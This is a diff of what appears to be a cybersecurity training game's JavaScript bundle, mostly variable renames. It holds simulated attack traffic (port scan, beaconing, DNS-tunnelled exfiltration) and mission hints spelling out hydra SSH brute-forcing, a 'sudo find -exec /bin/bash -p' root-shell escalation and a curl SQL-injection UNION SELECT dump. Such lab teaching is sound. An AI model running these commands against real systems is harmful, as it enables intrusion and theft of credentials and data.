+      t2 += 6500;
       const form = `user=nora&pass=${pass}`;
-      cap.tcp(t, me, shop, sport(), 80, "HTTP", [[true, "POST /login HTTP/1.1", `POST /login HTTP/1.1\r
+      cap.tcp(t2, me, shop, sport(), 80, "HTTP", [[true, "POST /login HTTP/1.1", `POST /login HTTP/1.1\r
 Host: shop.tayri.lab\r
 Content-Type: application/x-www-form-urlencoded\r
 Content-Length: ${form.length}\r
@@ -7000,13 +7623,13 @@ Location: /\r
 Set-Cookie: session=${md52(pass)}\r
 \r
 `]]);
-      t += 3e3;
-      cap.dns(t, me, ns, "bank.tayri.lab", bank);
-      cap.tls(t + 40, me, bank, sport(), "bank.tayri.lab", [540, 1400, 620, 900]);
-      t += 1500;
+      t2 += 3e3;
+      cap.dns(t2, me, ns, "bank.tayri.lab", bank);
+      cap.tls(t2 + 40, me, bank, sport(), "bank.tayri.lab", [540, 1400, 620, 900]);
+      t2 += 1500;
       for (let i = 0; i < 4; i++) {
-        cap.tls(t, pick(others), "198.51.100.62", sport(), "mail.example", [500, 900]);
-        t += rand(500, 1500);
+        cap.tls(t2, pick(others), "198.51.100.62", sport(), "mail.example", [500, 900]);
+        t2 += rand(500, 1500);
       }
       save(w, "/home/learner/cafe.pcap", cap);
       return START;
@@ -7038,40 +7661,40 @@ tcpdump can filter on flags. \`tcp[tcpflags] == tcp-syn\` keeps only the packets
       attacker(w);
       const srv = "10.10.10.20", bad = this._bad = `203.0.113.${rand(30, 220)}`, door = this._door = pick([8080, 8443, 9090, 8888]);
       const cap = new Capture(T0());
-      let t = 0;
+      let t2 = 0;
       const good = [14, 27, 63, 88, 91].map((n) => `198.51.100.${n}`);
-      const buy = () => cap.tcp(t, pick(good), srv, sport(), 80, "HTTP", [get(pick(["/", "/products?category=bags", "/reviews", "/search?q=rope"]), "shop.tayri.lab"), ok("<h1>Tayri Gear</h1>")]);
+      const buy = () => cap.tcp(t2, pick(good), srv, sport(), 80, "HTTP", [get(pick(["/", "/products?category=bags", "/reviews", "/search?q=rope"]), "shop.tayri.lab"), ok("<h1>Tayri Gear</h1>")]);
       for (let i = 0; i < 14; i++) {
         buy();
-        t += rand(300, 1500);
+        t2 += rand(300, 1500);
       }
       const ports = [21, 22, 23, 25, 53, 80, 110, 111, 135, 139, 143, 389, 443, 445, 587, 993, 995, 1433, 1521, 2049, 3e3, 3306, 3389, 5e3, 5432, 5900, 6379, 8e3, 8080, 8443, 8888, 9090, 9200, 27017];
       this._n = ports.length;
       const open = [22, 80, door], sp = 51234;
       ports.forEach((q, i) => {
-        const at = t + i * 11, C = { src: bad, dst: srv, sport: sp, dport: q, proto: "TCP" }, S = { src: srv, dst: bad, sport: q, dport: sp, proto: "TCP" };
+        const at = t2 + i * 11, C = { src: bad, dst: srv, sport: sp, dport: q, proto: "TCP" }, S = { src: srv, dst: bad, sport: q, dport: sp, proto: "TCP" };
         cap.add(at, { ...C, flags: "S", seq: 7e3 + i });
         if (open.includes(q)) {
           cap.add(at + 4, { ...S, flags: "S.", seq: 9e3 + i, ack: 7001 + i });
           cap.add(at + 8, { ...C, flags: "R", seq: 7001 + i });
         } else cap.add(at + 4, { ...S, flags: "R.", ack: 7001 + i });
       });
-      t += 1200;
+      t2 += 1200;
       for (let i = 0; i < 6; i++) {
         buy();
-        t += rand(300, 1200);
+        t2 += rand(300, 1200);
       }
-      cap.tcp(t, bad, srv, sport(), door, "HTTP", [get("/", "shop.tayri.lab:" + door, "curl/8.9.1"), ok('<h1>Backup console</h1><a href="/export/users.sql">export</a>')]);
-      t += 4e3;
-      cap.tcp(t, bad, srv, sport(), door, "HTTP", [get("/export/users.sql", "shop.tayri.lab:" + door, "curl/8.9.1"), ok(`-- customer accounts, exported without a login
+      cap.tcp(t2, bad, srv, sport(), door, "HTTP", [get("/", "shop.tayri.lab:" + door, "curl/8.9.1"), ok('<h1>Backup console</h1><a href="/export/users.sql">export</a>')]);
+      t2 += 4e3;
+      cap.tcp(t2, bad, srv, sport(), door, "HTTP", [get("/export/users.sql", "shop.tayri.lab:" + door, "curl/8.9.1"), ok(`-- customer accounts, exported without a login
 INSERT INTO users VALUES (1,'nora');
 INSERT INTO users VALUES (2,'sam');
 -- ${flag}
 `, "text/plain")]);
-      t += 2e3;
+      t2 += 2e3;
       for (let i = 0; i < 8; i++) {
         buy();
-        t += rand(300, 1500);
+        t2 += rand(300, 1500);
       }
       save(w, "/home/learner/dmz.pcap", cap);
       return START;
@@ -7105,17 +7728,17 @@ The capture is \`office.pcap\`. The office machines are \`10.60.0.x\`.`,
     build(w) {
       const flag = this._flag = flagFor("beacon");
       attacker(w);
-      const sick = this._sick = `10.60.0.${rand(20, 80)}`, c2 = this._c2 = `203.0.113.${rand(30, 220)}`, gap = this._gap = pick([30, 45, 60, 90]), dom = this._dom = pick(["skyloft.test", "cloudpaw.test", "fastbyte.test"]);
+      const sick = this._sick = `10.60.0.${rand(20, 80)}`, c22 = this._c2 = `203.0.113.${rand(30, 220)}`, gap = this._gap = pick([30, 45, 60, 90]), dom = this._dom = pick(["skyloft.test", "cloudpaw.test", "fastbyte.test"]);
       const cap = new Capture(T0()), ns = "10.60.0.1";
       const pcs = [101, 112, 123, 134].map((n) => `10.60.0.${n}`).concat(sick);
       const sites = [["news.example", "198.51.100.61"], ["video.example", "198.51.100.62"], ["mail.example", "198.51.100.63"], ["docs.example", "198.51.100.64"]];
       const total = gap * 14 * 1e3;
       for (let i = 0; i < 46; i++) {
-        const t = rand(0, total), s2 = pick(sites), c3 = pick(pcs);
-        cap.dns(t, c3, ns, s2[0], s2[1]);
-        cap.tls(t + 40, c3, s2[1], sport(), s2[0], [rand(300, 900), rand(900, 1400), rand(200, 900), 1400]);
+        const t2 = rand(0, total), s2 = pick(sites), c3 = pick(pcs);
+        cap.dns(t2, c3, ns, s2[0], s2[1]);
+        cap.tls(t2 + 40, c3, s2[1], sport(), s2[0], [rand(300, 900), rand(900, 1400), rand(200, 900), 1400]);
       }
-      for (let i = 0; i < 14; i++) cap.tls(3e3 + i * gap * 1e3, sick, c2, sport(), "cdn-telemetry.example", [96, 64]);
+      for (let i = 0; i < 14; i++) cap.tls(3e3 + i * gap * 1e3, sick, c22, sport(), "cdn-telemetry.example", [96, 64]);
       const hex = [...`${flag}
 `].map((q) => q.charCodeAt(0).toString(16).padStart(2, "0")).join("").match(/.{1,10}/g);
       hex.forEach((q, i) => cap.dns(gap * 5e3 + i * 1700, sick, ns, `${q}.${i}.sync.${dom}`, "203.0.113.9", "A"));
@@ -7217,12 +7840,12 @@ The router is \`ssh netadmin@router\`, and a guest laptop for testing is \`ssh g
       return [[s2("desk01", "10.30.20.10", 80), "the office can open the erp page"], [!s2("laptop", "10.30.20.10", 80) && !s2("laptop", "10.30.20.20", 5432) && !s2("laptop", "10.30.20.20", 22), "guests cannot reach any server"], [!s2("desk01", "10.30.20.20", 5432) && !s2("desk01", "10.30.20.10", 22), "office computers reach nothing on the servers except the erp page"], [s2("tayri", "10.30.20.20", 22) && s2("tayri", "10.30.30.50", 22), "your machine can use SSH to the servers and the laptop"], [s2("erp", "10.30.20.20", 5432), "erp can still use its database"]];
     },
     steps: [
-      { do: "See the problem through a guest's eyes. Log in to the guest laptop and try the database port.", hint: "ssh guest@laptop   then   nc -zv db 5432   and   exit", check: (p) => p.cmds.some((c2) => c2.host === "laptop" && /5432.*open/.test(c2.out)) },
+      { do: "See the problem through a guest's eyes. Log in to the guest laptop and try the database port.", hint: "ssh guest@laptop   then   nc -zv db 5432   and   exit", check: (p) => p.cmds.some((c3) => c3.host === "laptop" && /5432.*open/.test(c3.out)) },
       { do: "Log in to the router and look at the default for traffic that passes through. It is the word before **(routed)**. What is it?", hint: "exit the laptop first, then   ssh netadmin@router   and   sudo ufw status", ask: { accept: "allow", why: "Everything that no rule mentions gets through. It should be the other way round.", nope: 'Read the "Default:" line of sudo ufw status.' } },
       { do: "Write the exceptions first, so nobody is cut off. Let the **office network** reach the erp page, port 80.", hint: "sudo ufw route allow from 10.30.10.0/24 to 10.30.20.10 port 80", check: (p) => p.host("router").fw.froutes.some((r) => r.act === "allow" && r.from === "10.30.10.0/24" && /^10\.30\.20\.10(\/32)?$/.test(r.to) && r.port === "80") },
       { do: "Let **your own machine** use SSH to anywhere.", hint: "sudo ufw route allow from 10.30.10.5 to any port 22", check: (p) => p.host("router").fw.froutes.some((r) => r.act === "allow" && /^10\.30\.10\.5(\/32)?$/.test(r.from) && r.port === "22") },
       { do: "Now close everything else.", hint: "sudo ufw default deny routed", check: (p) => p.host("router").fw.rdef === "deny" && p.host("router").fw.on },
-      { do: "Be the guest once more and try the database again. Use nc and not ping: ufw lets ping through on purpose.", hint: "exit   then   ssh guest@laptop   then   nc -zv db 5432", check: (p) => p.cmds.some((c2) => c2.host === "laptop" && /5432.*timed out/.test(c2.out)) },
+      { do: "Be the guest once more and try the database again. Use nc and not ping: ufw lets ping through on purpose.", hint: "exit   then   ssh guest@laptop   then   nc -zv db 5432", check: (p) => p.cmds.some((c3) => c3.host === "laptop" && /5432.*timed out/.test(c3.out)) },
       submitStep("Check all zones at once, and submit the flag. Note that erp still reaches its database: they are in the same zone, so that traffic never passes the router.", check2)
     ]
   }, {
@@ -7255,8 +7878,8 @@ kiosk,${ip},${this._evil}
       return START;
     },
     audit(w) {
-      const t = w.trip(w.hosts.tayri, "198.51.100.10", 80);
-      return [[t.ok, "your machine still reaches the outside"], [!t.hops.some((h2) => h2.host.name === "kiosk"), "your traffic no longer passes through the stranger"], [!!w.hosts.tayri.arp["10.40.0.1"]?.perm && w.hosts.tayri.arp["10.40.0.1"].mac === this._mac, "the real gateway address is pinned, so new lies are ignored"]];
+      const t2 = w.trip(w.hosts.tayri, "198.51.100.10", 80);
+      return [[t2.ok, "your machine still reaches the outside"], [!t2.hops.some((h2) => h2.host.name === "kiosk"), "your traffic no longer passes through the stranger"], [!!w.hosts.tayri.arp["10.40.0.1"]?.perm && w.hosts.tayri.arp["10.40.0.1"].mac === this._mac, "the real gateway address is pinned, so new lies are ignored"]];
     },
     steps: [
       { do: "Trace the way to `portal.tayri.lab`. The first hop should be your gateway, but something else is there. What is the **IP address** of that first hop?", hint: "traceroute portal.tayri.lab", ask: { accept() {
@@ -7427,7 +8050,7 @@ This mission also shows the defender's side of the same event: your guessing wil
     steps: [
       { do: "Confirm SSH is open on the shop host.", hint: "nmap -p 22 shop.tayri.lab", check: (p) => p.out(/22\/tcp\s+open/, /nmap/) },
       { do: 'Guess the password for the user "deploy" over SSH with hydra and the common wordlist.', hint: "hydra -l deploy -P /usr/share/wordlists/common.txt ssh://shop.tayri.lab", check: (p) => p.out(/login:\s*deploy\s+password:/, /hydra/) },
-      { do: "Log in over SSH as deploy with the password you found.", hint: "ssh deploy@shop.tayri.lab \u2014 type the password when asked.", check: (p) => p.asUser("deploy", /./) && p.cmds.some((c2) => c2.now?.host === "web01") },
+      { do: "Log in over SSH as deploy with the password you found.", hint: "ssh deploy@shop.tayri.lab \u2014 type the password when asked.", check: (p) => p.asUser("deploy", /./) && p.cmds.some((c3) => c3.now?.host === "web01") },
       { do: "Read user.txt in the deploy home folder and submit the flag.", hint: "cat ~/user.txt once you are logged in", check: (p) => p.flags.size > 0 }
     ]
   });
@@ -7454,7 +8077,7 @@ Great work. find can run any command with -exec, so "sudo find" as root is "root
     },
     steps: [
       { do: "You are deploy on web01. List what you are allowed to run with sudo.", hint: "sudo -l", check: (p) => p.onHost("web01", /sudo -l/) && p.out(/NOPASSWD.*find/, /sudo -l/) },
-      { do: "deploy can run find as root. find can launch any program with -exec. Use it to get a root shell.", hint: "sudo find . -maxdepth 0 -exec /bin/bash -p \\;", check: (p) => p.cmds.some((c2) => c2.now?.host === "web01" && c2.now?.user === "root") || p.events(/uid change/, { host: "web01" }) },
+      { do: "deploy can run find as root. find can launch any program with -exec. Use it to get a root shell.", hint: "sudo find . -maxdepth 0 -exec /bin/bash -p \\;", check: (p) => p.cmds.some((c3) => c3.now?.host === "web01" && c3.now?.user === "root") || p.events(/uid change/, { host: "web01" }) },
       { do: "As root, read /root/root.txt and submit the flag.", hint: "cat /root/root.txt", check: (p) => p.flags.size > 0 }
     ]
   });
@@ -7573,8 +8196,8 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
       { do: "First, prove the hole is real: dump the users table with UNION SELECT through the products page.", hint: `curl -s "http://shop.tayri.lab/products?category=x' UNION SELECT name,password,role FROM users -- -"`, check: (p) => p.out(/[a-f0-9]{32}|admin/, /UNION SELECT/i) },
       { do: "Log into the shop host as ops and open /etc/shop/shop.conf.", hint: "ssh ops@shop.tayri.lab, then sudo cat /etc/shop/shop.conf", check: (p) => p.onHost("web01", /shop\.conf/) },
       { do: "Turn off the unsafe query builder: set unsafe_sql to no. Then set escape_html to yes and check_invoice_owner to yes, and ping_tool to off.", hint: `Use sed, e.g. sudo sed -i 's/unsafe_sql = yes/unsafe_sql = no/' /etc/shop/shop.conf  (repeat for the others), or edit with: sudo nano /etc/shop/shop.conf`, check: (p) => {
-        const c2 = p.host("web01")?.parseConf("/etc/shop/shop.conf") || {};
-        return c2.unsafe_sql === "no" && c2.escape_html === "yes" && c2.check_invoice_owner === "yes";
+        const c3 = p.host("web01")?.parseConf("/etc/shop/shop.conf") || {};
+        return c3.unsafe_sql === "no" && c3.escape_html === "yes" && c3.check_invoice_owner === "yes";
       } },
       { do: "Restart nginx so the new settings load.", hint: "sudo systemctl restart nginx", check: (p) => p.onHost("web01", /systemctl restart nginx|service nginx restart/) },
       { do: "Run the same UNION SELECT attack again from your attacker machine. It must no longer dump data.", hint: `The earlier curl should now return normal rows or nothing, not the users table.`, check: (p) => {
@@ -7603,15 +8226,15 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
       return r;
     };
     m2.steps.forEach((s2) => {
-      const c2 = s2.check;
+      const c3 = s2.check;
       s2.check = (p) => {
         p._mission = m2;
-        return c2.call(m2, p);
+        return c3.call(m2, p);
       };
     });
   });
   var TRACKS = ["Foundations", "Networking Basics", "Traffic Analysis", "Attack", "Defense", "Network Defense"];
-  var byId = (id) => MISSIONS.find((m2) => m2.id === id);
+  var byId2 = (id) => MISSIONS.find((m2) => m2.id === id);
 
   // src/ui/browser.js
   function BrowserApp(done, onPick, onCampaign) {
@@ -7650,8 +8273,8 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
   var CORE = [388, 310];
   var PAD = 0.2;
   var smooth = (a, b, x) => {
-    const t = Math.min(1, Math.max(0, (x - a) / (b - a)));
-    return t * t * (3 - 2 * t);
+    const t2 = Math.min(1, Math.max(0, (x - a) / (b - a)));
+    return t2 * t2 * (3 - 2 * t2);
   };
   var calm = () => matchMedia("(prefers-reduced-motion: reduce)").matches;
   var art = null;
@@ -7667,10 +8290,10 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
   var mesh = null;
   function buildMesh(img) {
     if (mesh) return mesh;
-    const c2 = document.createElement("canvas");
-    c2.width = W;
-    c2.height = H;
-    const g = c2.getContext("2d", { willReadFrequently: true });
+    const c3 = document.createElement("canvas");
+    c3.width = W;
+    c3.height = H;
+    const g = c3.getContext("2d", { willReadFrequently: true });
     g.drawImage(img, 0, 0);
     const px = g.getImageData(0, 0, W, H).data;
     const verts = [], cells = [], cw = W / COLS, ch = H / ROWS;
@@ -7713,13 +8336,13 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
         this.img = img;
         this.mesh = buildMesh(img);
       });
-      const loop = (t) => {
+      const loop = (t2) => {
         if (this.dead) return;
         this.raf = requestAnimationFrame(loop);
-        if (t - this.last < this.gap) return;
-        const dt = Math.min(0.1, (t - this.last) / 1e3);
-        this.last = t;
-        this.step(dt, (t - this.t0) / 1e3);
+        if (t2 - this.last < this.gap) return;
+        const dt = Math.min(0.1, (t2 - this.last) / 1e3);
+        this.last = t2;
+        this.step(dt, (t2 - this.t0) / 1e3);
         this.subs.forEach((f2) => f2(dt));
       };
       this.raf = requestAnimationFrame(loop);
@@ -7767,26 +8390,26 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
       this.speaking = on;
       return this;
     }
-    step(dt, t) {
-      const c2 = this.cur, k = 1 - Math.exp(-dt * 4.2);
-      for (const n in this.goal) c2[n] += (this.goal[n] - c2[n]) * k;
+    step(dt, t2) {
+      const c3 = this.cur, k = 1 - Math.exp(-dt * 4.2);
+      for (const n in this.goal) c3[n] += (this.goal[n] - c3[n]) * k;
       this.kick *= Math.exp(-dt * 1.9);
       if (this.sheen >= 0) {
         this.sheen += dt / 1.3;
         if (this.sheen > 1.2) this.sheen = -1;
       }
-      if (this.img && this.mesh) this.draw(calm() ? 0 : t);
+      if (this.img && this.mesh) this.draw(calm() ? 0 : t2);
     }
-    draw(t) {
-      const g = this.canvas.getContext("2d"), c2 = this.cur, { verts, cells } = this.mesh;
+    draw(t2) {
+      const g = this.canvas.getContext("2d"), c3 = this.cur, { verts, cells } = this.mesh;
       const S = this.canvas.width / (W * (1 + PAD * 2)), ox = W * PAD * S, oy = H * PAD * S;
       g.setTransform(1, 0, 0, 1, 0, 0);
       g.globalCompositeOperation = "source-over";
       g.globalAlpha = 1;
       g.clearRect(0, 0, this.canvas.width, this.canvas.height);
-      if (c2.alpha < 0.01) return;
-      const breath = Math.sin(t * 1.25), slow = Math.sin(t * 0.7 + 1);
-      const spread = c2.spread * 0.16 + this.kick * 0.17 + breath * 0.014, raise = [c2.left, c2.right];
+      if (c3.alpha < 0.01) return;
+      const breath = Math.sin(t2 * 1.25), slow = Math.sin(t2 * 0.7 + 1);
+      const spread = c3.spread * 0.16 + this.kick * 0.17 + breath * 0.014, raise = [c3.left, c3.right];
       const bend = (v) => {
         let { x, y } = v;
         const [px, py] = SHOULDER[v.side];
@@ -7796,13 +8419,13 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
           x = px + dx * co - dy * si;
           y = py + dx * si + dy * co;
         }
-        x += v.head * c2.look * 6;
-        y += v.head * (Math.abs(c2.look) * 1.5);
+        x += v.head * c3.look * 6;
+        y += v.head * (Math.abs(c3.look) * 1.5);
         y -= v.chest * (breath * 2.6 + this.kick * 7);
         return [x * S + ox, y * S + oy];
       };
       const P = verts.map(bend);
-      g.globalAlpha = Math.min(1, c2.alpha);
+      g.globalAlpha = Math.min(1, c3.alpha);
       for (const [a, b, d, e] of cells) {
         this.tri(g, verts, P, a, b, d);
         this.tri(g, verts, P, e, d, b);
@@ -7810,15 +8433,15 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
       g.setTransform(1, 0, 0, 1, 0, 0);
       g.globalAlpha = 1;
       g.globalCompositeOperation = "source-atop";
-      if (c2.lit < 0.99) {
-        g.fillStyle = `rgba(0,0,0,${1 - c2.lit})`;
+      if (c3.lit < 0.99) {
+        g.fillStyle = `rgba(0,0,0,${1 - c3.lit})`;
         g.fillRect(0, 0, this.canvas.width, this.canvas.height);
       }
       if (this.sheen >= 0) {
         const y = (this.sheen * 1.5 - 0.25) * this.canvas.height, r = this.canvas.height * 0.16;
         const gr = g.createLinearGradient(0, y - r, r * 0.8, y + r);
         gr.addColorStop(0, "rgba(255,255,255,0)");
-        gr.addColorStop(0.5, `rgba(255,255,255,${0.3 * c2.lit})`);
+        gr.addColorStop(0.5, `rgba(255,255,255,${0.3 * c3.lit})`);
         gr.addColorStop(1, "rgba(255,255,255,0)");
         g.fillStyle = gr;
         g.fillRect(0, 0, this.canvas.width, this.canvas.height);
@@ -7841,21 +8464,21 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
         g.fillStyle = gr;
         g.fillRect(x - R, y - R, R * 2, R * 2);
       };
-      const talk = this.speaking ? 0.5 + 0.5 * Math.sin(t * 9) * Math.sin(t * 5.3) : 0;
+      const talk = this.speaking ? 0.5 + 0.5 * Math.sin(t2 * 9) * Math.sin(t2 * 5.3) : 0;
       g.globalCompositeOperation = "source-atop";
-      glow(CORE, 95, Math.min(1, c2.core * (0.5 + 0.12 * breath) + talk * 0.28 + this.kick * 0.3));
+      glow(CORE, 95, Math.min(1, c3.core * (0.5 + 0.12 * breath) + talk * 0.28 + this.kick * 0.3));
       g.globalCompositeOperation = "lighter";
-      const blink = t % 6.1 < 0.12 ? 0.1 : 1;
+      const blink = t2 % 6.1 < 0.12 ? 0.1 : 1;
       for (const e of EYES) {
-        glow(e, 5, Math.min(1, c2.eyes * blink));
-        glow(e, 20 + this.kick * 16, Math.min(1, c2.eyes * blink * (0.34 + talk * 0.2 + this.kick * 0.5)));
+        glow(e, 5, Math.min(1, c3.eyes * blink));
+        glow(e, 20 + this.kick * 16, Math.min(1, c3.eyes * blink * (0.34 + talk * 0.2 + this.kick * 0.5)));
       }
     }
     tri(g, V, P, i, j, k) {
-      const [x0, y0] = P[i], [x1, y1] = P[j], [x2, y2] = P[k], a = V[i], b = V[j], c2 = V[k];
-      const det = (b.x - a.x) * (c2.y - a.y) - (c2.x - a.x) * (b.y - a.y);
-      const m11 = ((x1 - x0) * (c2.y - a.y) - (x2 - x0) * (b.y - a.y)) / det, m21 = ((x2 - x0) * (b.x - a.x) - (x1 - x0) * (c2.x - a.x)) / det;
-      const m12 = ((y1 - y0) * (c2.y - a.y) - (y2 - y0) * (b.y - a.y)) / det, m22 = ((y2 - y0) * (b.x - a.x) - (y1 - y0) * (c2.x - a.x)) / det;
+      const [x0, y0] = P[i], [x1, y1] = P[j], [x2, y2] = P[k], a = V[i], b = V[j], c3 = V[k];
+      const det = (b.x - a.x) * (c3.y - a.y) - (c3.x - a.x) * (b.y - a.y);
+      const m11 = ((x1 - x0) * (c3.y - a.y) - (x2 - x0) * (b.y - a.y)) / det, m21 = ((x2 - x0) * (b.x - a.x) - (x1 - x0) * (c3.x - a.x)) / det;
+      const m12 = ((y1 - y0) * (c3.y - a.y) - (y2 - y0) * (b.y - a.y)) / det, m22 = ((y2 - y0) * (b.x - a.x) - (y1 - y0) * (c3.x - a.x)) / det;
       const mx = (x0 + x1 + x2) / 3, my = (y0 + y1 + y2) / 3, grow = (x, y) => {
         const dx = x - mx, dy = y - my, l = Math.hypot(dx, dy) || 1;
         return [x + dx / l * 1.1, y + dy / l * 1.1];
@@ -7869,7 +8492,7 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
       g.closePath();
       g.clip();
       g.setTransform(m11, m12, m21, m22, x0 - m11 * a.x - m21 * a.y, y0 - m12 * a.x - m22 * a.y);
-      const sx = Math.max(0, Math.min(a.x, b.x, c2.x) - 3), sy = Math.max(0, Math.min(a.y, b.y, c2.y) - 3), sw = Math.min(W - sx, W / COLS + 6), sh = Math.min(H - sy, H / ROWS + 6);
+      const sx = Math.max(0, Math.min(a.x, b.x, c3.x) - 3), sy = Math.max(0, Math.min(a.y, b.y, c3.y) - 3), sw = Math.min(W - sx, W / COLS + 6), sh = Math.min(H - sy, H / ROWS + 6);
       g.drawImage(this.img, sx, sy, sw, sh, sx, sy, sw, sh);
       g.restore();
     }
@@ -7886,9 +8509,9 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
     const walk = document.createTreeWalker(node, NodeFilter.SHOW_TEXT);
     const texts = [];
     while (walk.nextNode()) texts.push(walk.currentNode);
-    for (const t of texts) {
+    for (const t2 of texts) {
       const f2 = document.createDocumentFragment();
-      for (const word of t.textContent.split(/(\s+)/)) {
+      for (const word of t2.textContent.split(/(\s+)/)) {
         if (/^\s*$/.test(word)) {
           f2.append(word);
           continue;
@@ -7901,7 +8524,7 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
         }
         f2.append(w);
       }
-      t.replaceWith(f2);
+      t2.replaceWith(f2);
     }
     let i = 0, over = false, id;
     const finish2 = () => {
@@ -7989,7 +8612,7 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
 
   // src/ui/story.js
   var wait = (ms) => new Promise((r) => setTimeout(r, ms));
-  function stage(cls, head, body) {
+  function stage(cls, head, body2) {
     return new Promise((resolve) => {
       document.querySelector(".story")?.remove();
       const main2 = h("div", { class: "st-main" }, head.kicker && h("div", { class: "st-kick" }, head.kicker), head.title && h("h1", {}, head.title));
@@ -8015,7 +8638,7 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
       el("#root").append(root);
       root.focus();
       k.pose({ spread: 0.15, look: -1 }).enter();
-      body({ main: main2, end });
+      body2({ main: main2, end });
     });
   }
   var scene = ({ kicker, title, lines: lines2, next = "Continue", skip = "Skip" }) => briefing({ lines: lines2, go: next, skip, kicker: [kicker, title].filter(Boolean).join(" \xB7 ") });
@@ -8070,8 +8693,8 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
         this.onSay?.(text);
         const n = h("div", { class: "radio " + kind, role: "status" }, h("img", { src: "brand.png", alt: "" }), h("div", {}, h("div", { class: "kname" }, "Arch Knight"), h("p", {}, text)));
         this.host.append(n);
-        const t = 2200 + text.length * 48;
-        await Promise.race([wait(this.q.length ? Math.min(t, 3800) : t), new Promise((r) => n.addEventListener("click", r))]);
+        const t2 = 2200 + text.length * 48;
+        await Promise.race([wait(this.q.length ? Math.min(t2, 3800) : t2), new Promise((r) => n.addEventListener("click", r))]);
         n.classList.add("bye");
         await wait(260);
         n.remove();
@@ -8100,14 +8723,14 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
   var DAY = 864e5;
   function loadCase() {
     try {
-      const c2 = JSON.parse(store2()?.getItem(KEY3) || "null");
-      return c2?.v === 1 ? c2 : null;
+      const c3 = JSON.parse(store2()?.getItem(KEY3) || "null");
+      return c3?.v === 1 ? c3 : null;
     } catch {
       return null;
     }
   }
-  function saveCase(c2) {
-    store2()?.setItem(KEY3, JSON.stringify(c2));
+  function saveCase(c3) {
+    store2()?.setItem(KEY3, JSON.stringify(c3));
   }
   function dropCase() {
     store2()?.removeItem(KEY3);
@@ -8117,7 +8740,7 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
     const deployPw = pick(simple);
     let supportPw = pick(simple);
     while (supportPw === deployPw) supportPw = pick(simple);
-    const c2 = {
+    const c3 = {
       v: 1,
       start: Date.now(),
       chapter: 0,
@@ -8134,29 +8757,29 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
     const h2 = w.addHost({ name: "x", ip: "10.0.0.1" });
     for (const n of [7, 8]) {
       h2.fs.put("/tmp/o.csv", orders(n));
-      const { out } = await w.run(h2, "root", `openssl enc -aes-256-cbc -pbkdf2 -a -in /tmp/o.csv -pass pass:${archivePass(c2)}`);
-      c2.facts.archives[n] = out;
+      const { out } = await w.run(h2, "root", `openssl enc -aes-256-cbc -pbkdf2 -a -in /tmp/o.csv -pass pass:${archivePass(c3)}`);
+      c3.facts.archives[n] = out;
     }
     w.dispose();
-    return c2;
+    return c3;
   }
-  var archivePass = (c2) => `${c2.facts.supportPw}-${HOUR}`;
+  var archivePass = (c3) => `${c3.facts.supportPw}-${HOUR}`;
   var PEOPLE = ["R. Aldous", "P. Imre", "S. Okafor", "T. Lindqvist", "H. Marsh", "V. Osei", "L. Farrow", "K. Duarte"];
   function orders(n) {
     return "order,customer,card,total\n" + PEOPLE.map((p, i) => `${n}${String(410 + i * 7)},${p},**** ${1e3 + (n * 977 + i * 1313) % 8999},${(19 + (n * 31 + i * 47) % 160).toFixed(2)}`).join("\n") + `
 # pulled night ${n}
 `;
   }
-  function nightAt(c2, n, sec = 0) {
-    const d = new Date(c2.start - (9 - n) * DAY);
+  function nightAt(c3, n, sec = 0) {
+    const d = new Date(c3.start - (9 - n) * DAY);
     d.setHours(2, 17, 0, 0);
     return d.getTime() + sec * 1e3;
   }
-  var dayOf = (c2, back) => {
-    const d = new Date(c2.start - back * DAY);
+  var dayOf = (c3, back) => {
+    const d = new Date(c3.start - back * DAY);
     return d.toLocaleDateString("en-GB", { day: "numeric", month: "long" });
   };
-  function packHome(c2, host, home2) {
+  function packHome(c3, host, home2) {
     const out = {};
     let size = 0;
     for (const p of host.fs.walk(home2)) {
@@ -8166,13 +8789,13 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
       if (size > 6e4) break;
       out[rel] = { c: n.content, m: n.mode };
     }
-    c2.home = out;
+    c3.home = out;
   }
-  function unpackHome(c2, host, user) {
+  function unpackHome(c3, host, user) {
     const home2 = host.users[user].home;
     const dir = home2 + "/case";
     host.fs.mkdirp(dir, { owner: user, group: user });
-    for (const [rel, f2] of Object.entries(c2.home)) {
+    for (const [rel, f2] of Object.entries(c3.home)) {
       const parts = rel.split("/").slice(0, -1);
       let at = home2;
       for (const s2 of parts) {
@@ -8183,17 +8806,17 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
     }
   }
   var PARTS = ["done", "evidence", "choices", "home", "night", "ending", "wrong"];
-  function mark(c2, i) {
-    (c2.marks ??= {})[i] = JSON.parse(JSON.stringify(Object.fromEntries(PARTS.map((k) => [k, c2[k] ?? null]))));
+  function mark(c3, i) {
+    (c3.marks ??= {})[i] = JSON.parse(JSON.stringify(Object.fromEntries(PARTS.map((k) => [k, c3[k] ?? null]))));
   }
-  function rewind(c2, i) {
-    if (!c2.marks?.[i]) return false;
-    Object.assign(c2, JSON.parse(JSON.stringify(c2.marks[i])));
-    c2.chapter = i;
-    for (const k of Object.keys(c2.marks)) if (+k > i) delete c2.marks[k];
